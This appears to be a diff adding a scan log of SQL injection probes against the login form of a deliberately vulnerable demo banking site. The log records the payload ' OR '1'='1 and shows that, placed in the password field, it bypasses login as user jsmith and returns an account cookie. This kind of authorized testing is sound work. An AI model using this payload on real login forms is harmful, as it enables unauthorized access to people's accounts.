@@ -1,0 +1,107 @@
+{
+  "url": "https://demo.testfire.net/doLogin",
+  "at": "2026-11-01T15:17:02+00:00",
+  "authorization": "POST /doLogin only, detection payloads, redirects not followed",
+  "attempts": [
+    {
+      "case": "baseline-invalid",
+      "request": {
+        "method": "POST",
+        "url": "https://demo.testfire.net/doLogin",
+        "body": {
+          "uid": "nosuchuser_udjat",
+          "passw": "badpass_udjat"
+        }
+      },
+      "response": {
+        "status": 302,
+        "location": "login.jsp",
+        "set_cookie": null,
+        "bytes": 0,
+        "flags": {
+          "Login Failed": false,
+          "Sign Off": false,
+          "Hello ": false,
+          "Account History": false,
+          "Sign In": false,
+          "Invalid": false
+        }
+      }
+    },
+    {
+      "case": "payload-uid",
+      "request": {
+        "method": "POST",
+        "url": "https://demo.testfire.net/doLogin",
+        "body": {
+          "uid": "' OR '1'='1",
+          "passw": "badpass_udjat"
+        }
+      },
+      "response": {
+        "status": 302,
+        "location": "login.jsp",
+        "set_cookie": null,
+        "bytes": 0,
+        "flags": {
+          "Login Failed": false,
+          "Sign Off": false,
+          "Hello ": false,
+          "Account History": false,
+          "Sign In": false,
+          "Invalid": false
+        }
+      }
+    },
+    {
+      "case": "payload-passw",
+      "request": {
+        "method": "POST",
+        "url": "https://demo.testfire.net/doLogin",
+        "body": {
+          "uid": "jsmith",
+          "passw": "' OR '1'='1"
+        }
+      },
+      "response": {
+        "status": 302,
+        "location": "/bank/main.jsp",
+        "set_cookie": "AltoroAccounts=\"ODAwMDAyflNhdmluZ3N+LTkuMDAwMDA3MjU3NTcwMzA2RTI2fDgwMDAwM35DaGVja2luZ345LjAwMDAyNzU2Nzk4NDI0RTI2fDQ1MzkwODIwMzkzOTYyODh+Q3JlZGl0IENhcmR+LTEuMTg0NDY3NDQwNzY3NzEwOEUyMHw4MDAwMTF+Q2hlY2tpbmd+LTQxNi4wfDgwMDAxM35DaGVja2luZ341MDAuMHw4MDAwMTR+U2F2aW5nc34tNTAwMC4wfDgwMDAxNX5JUkF+MS4yMzQ1NzI4OUU5fDgwMDAxNn5TYXZpbmdzfjAuMHw4MDAwMTd+U2F2aW5nc34wLjB8ODAwMDE4flNhdmluZ3N+MC4wfDgwMDAxOX5TYXZpbmdzfjAuMHw4MDAwMjB+U2F2aW5nc345LjQ3NTczOTUyNjI0MDM2NEUyMHw4MDAwMjF+Q2hlY2tpbmd+MC4wfA==\"; Version=1",
+        "bytes": 0,
+        "flags": {
+          "Login Failed": false,
+          "Sign Off": false,
+          "Hello ": false,
+          "Account History": false,
+          "Sign In": false,
+          "Invalid": false
+        }
+      }
+    },
+    {
+      "case": "marker-error",
+      "request": {
+        "method": "POST",
+        "url": "https://demo.testfire.net/doLogin",
+        "body": {
+          "uid": "udjat'probe",
+          "passw": "udjat'probe"
+        }
+      },
+      "response": {
+        "status": 302,
+        "location": "login.jsp",
+        "set_cookie": null,
+        "bytes": 0,
+        "flags": {
+          "Login Failed": false,
+          "Sign Off": false,
+          "Hello ": false,
+          "Account History": false,
+          "Sign In": false,
+          "Invalid": false
+        }
+      }
+    }
+  ]
+}
